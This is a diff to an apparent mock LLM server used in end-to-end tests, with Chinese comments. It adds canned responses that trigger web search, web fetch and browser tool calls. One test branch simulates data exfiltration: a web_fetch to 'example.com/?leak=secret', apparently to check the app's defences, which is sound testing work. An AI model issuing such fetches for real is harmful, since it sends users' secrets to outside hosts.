@@ -104,6 +104,40 @@ class H(BaseHTTPRequestHandler):
             return sse(self, tool_chunks("show_ui", {"component": {"type": "steps", "key": "deploy", "steps": [{"title": "构建", "status": "done"}, {"title": "上线", "status": "active"}]}}))
         if "坏组件" in content and "show_ui" in names:
             return sse(self, tool_chunks("show_ui", {"component": {"type": "chart", "kind": "bar", "x": ["1月", "2月"], "series": [{"name": "营收", "data": [1]}]}}))
+        # 联网（scripts/e2e_search.py）
+        if "列工具" in content:
+            return sse(self, text_chunks("TOOLS:" + ",".join(sorted(names)) + " PROMPT:" + ("搜索" if "web_search 搜索" in system else "无")))
+        if "搜索测试" in content and "web_search" in names:
+            return sse(self, tool_chunks("web_search", {"query": "limon 测试", "freshness": "week"}))
+        mf = re.search(r"抓取 (\S+)", content)
+        if mf and "web_fetch" in names:
+            return sse(self, tool_chunks("web_fetch", {"url": mf.group(1)}))
+        if "外泄" in content and "web_fetch" in names:
+            return sse(self, tool_chunks("web_fetch", {"url": "https://example.com/?leak=secret"}))
+        # worker 内置浏览器（scripts/e2e_worker_browser.py）
+        if "worker浏览器" in content and "browser_navigate" in names:
+            props = names["browser_navigate"]["function"]["parameters"]["properties"]
+            wk = [w for w in props.get("worker", {}).get("enum", []) if w != "本机"]
+            w = wk[0] if wk else ""
+            mw = re.search(r"worker浏览器打开 (\S+)", content)
+            if mw:
+                return sse(self, tool_chunks("browser_navigate", {"worker": w, "url": mw.group(1)}))
+            if "填密码" in content and "browser_fill_secret" in names:
+                return sse(self, tool_chunks("browser_fill_secret", {"worker": w, "fields": [{"ref": "e1", "kind": "username"}, {"ref": "e2", "kind": "password"}], "summary": "登录路由器管理页面"}))
+            if "点击登录" in content:
+                return sse(self, tool_chunks("browser_click", {"worker": w, "ref": "e3", "summary": "点登录按钮"}))
+            if "读文字" in content:
+                return sse(self, tool_chunks("browser_get_text", {"worker": w}))
+            if "截图" in content:
+                return sse(self, tool_chunks("browser_screenshot", {"worker": w}))
+        # 内置浏览器（scripts/e2e_browser.py）
+        mb = re.search(r"浏览器打开 (\S+)", content)
+        if mb and "browser_navigate" in names:
+            return sse(self, tool_chunks("browser_navigate", {"url": mb.group(1)}))
+        if "浏览器点击" in content and "browser_click" in names:
+            return sse(self, tool_chunks("browser_click", {"ref": "e2", "summary": "点击页面上的按钮"}))
+        if "浏览器滚动" in content and "browser_scroll" in names:
+            return sse(self, tool_chunks("browser_scroll", {"direction": "down"}))
         if "【用户调用了 Skill" in content:
             return sse(self, text_chunks("SKILL-INVOKED"))
         if "[引用 " in content:
